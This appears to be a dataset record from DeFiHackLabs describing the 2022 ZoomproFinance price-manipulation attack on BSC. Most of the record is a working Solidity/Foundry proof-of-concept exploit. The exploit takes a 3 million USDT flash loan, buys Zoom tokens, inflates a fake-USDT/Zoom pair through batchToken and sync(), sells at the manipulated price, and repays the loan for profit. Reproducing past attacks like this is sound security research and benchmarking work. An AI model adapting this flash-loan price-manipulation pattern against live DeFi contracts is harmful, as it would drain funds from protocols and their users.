@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20220905_zoomprofinance",
+  "slug": "zoomprofinance_oraclemanipulat",
+  "vuln_type": "Oracle-Manipulation",
+  "protocol_name": "ZoomproFinance",
+  "attack_date": "2022-09-05",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "ZoomproFinance - Flashloans & Price Manipulation - Lost: 61,160 USDT - Lost: 61,160 USDT",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// Exploit Alert ref: https://twitter.com/blocksecteam/status/1567027459207606273?s=21&t=ZNoZgSdAuI4dJIFlMaTJeg\n// Origin Attack Transaction: 0xe176bd9cfefd40dc03508e91d856bd1fe72ffc1e9260cd63502db68962b4de1a\n// Blocksec Txinfo: https://tools.blocksec.com/tx/bsc/0xe176bd9cfefd40dc03508e91d856bd1fe72ffc1e9260cd63502db68962b4de1a\n\n// Attack Addr: 0xc578d755cd56255d3ff6e92e1b6371ba945e3984\n// Attack Contract: 0xb8d700f30d93fab242429245e892600dcc03935d\n\ninterface IUSD {\n    function batchToken(address[] calldata _addr, uint256[] calldata _num, address token) external;\n    function swapTokensForExactTokens(\n        uint256 amountIn,\n        uint256 amountOutMin,\n        address[] calldata path,\n        address to,\n        uint256 deadline\n    ) external returns (uint256[] memory amounts);\n    function buy(\n        uint256\n    ) external;\n    function sell(\n        uint256\n    ) external;\n    function getReserves() external view returns (uint112 _reserve0, uint112 _reserve1, uint32 _blockTimestampLast);\n    function sync() external;\n}\n\ncontract ContractTest is Test {\n    IPancakePair PancakePair = IPancakePair(0x7EFaEf62fDdCCa950418312c6C91Aef321375A00); // KIMO/WBNB pair\n    address private usdt = 0x55d398326f99059fF775485246999027B3197955;\n    address private swap = 0x5a9846062524631C01ec11684539623DAb1Fae58;\n    IERC20 Usdt = IERC20(usdt);\n    address private zoom = 0x9CE084C378B3E65A164aeba12015ef3881E0F853;\n    address private batch = 0x47391071824569F29381DFEaf2f1b47A4004933B; //Batch Token\n    address private fUSDT = 0x62D51AACb079e882b1cb7877438de485Cba0dD3f; // Fake USDT\n    address private pp = 0x1c7ecBfc48eD0B34AAd4a9F338050685E66235C5; // FakeUSDT/Zoom pair\n    IERC20 Zoom = IERC20(zoom);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 21_055_930); //fork bsc at block number 21055930\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"[Start] Attacker WBNB balance before exploit\", Usdt.balanceOf(address(this)), 18);\n\n        // flashloan - Brrow 3,000,000 USDT\n        PancakePair.swap(3_000_000_000_000_000_000_000_000, 0, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\n            \"[End] After repay, Profit: USDT balance of attacker\", Usdt.balanceOf(address(this)), 18\n        );\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) public {\n        uint256 ba = Usdt.balanceOf(address(this));\n        Usdt.approve(swap, 100_000_000_000_000_000_000_000_000_000_000_000_000);\n\n        // use usdt to swap zoom\n        IUSD(swap).buy(ba);\n        emit log_named_decimal_uint(\"Zoom balance of attacker:\", Zoom.balanceOf(address(this)), 18);\n\n        address[] memory n1 = new address[](1);\n        n1[0] = pp;\n        uint256[] memory n2 = new uint256[](1);\n        n2[0] = 1_000_000 ether;\n        emit log_named_decimal_uint(\n            \"Before manipulate price, Fake USDT balance of pair:\", IERC20(fUSDT).balanceOf(address(pp)), 18\n        );\n        emit log_named_decimal_uint(\"Before manipulate price, Zoom balance of pair:\", Zoom.balanceOf(address(pp)), 18);\n        IUSD(batch).batchToken(n1, n2, fUSDT);\n\n        emit log_named_decimal_uint(\n            \"After manipulate price, Fake USDT balance of pair:\", IERC20(fUSDT).balanceOf(address(pp)), 18\n        );\n        emit log_named_decimal_uint(\"After manipulate price, Zoom balance of pair:\", Zoom.balanceOf(address(pp)), 18);\n\n        // calling pair Fake USDT-Zoom sync() to update latest price\n        IUSD(pp).sync();\n\n        uint256 baz = Zoom.balanceOf(address(this));\n        Zoom.approve(swap, baz * 100);\n        IUSD(swap).sell(baz);\n\n        emit log_named_decimal_uint(\"After selling Zoom, USDT balance of attacker:\", Usdt.balanceOf(address(this)), 18);\n        //Repay flashloan\n        Usdt.transfer(address(PancakePair), (ba * 10_030) / 10_000);\n\n        uint256 U = Usdt.balanceOf(address(this));\n        IERC20(usdt).transfer(address(this), U);\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-09/ZoomproFinance_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "61,160 USDT"
+  }
+}
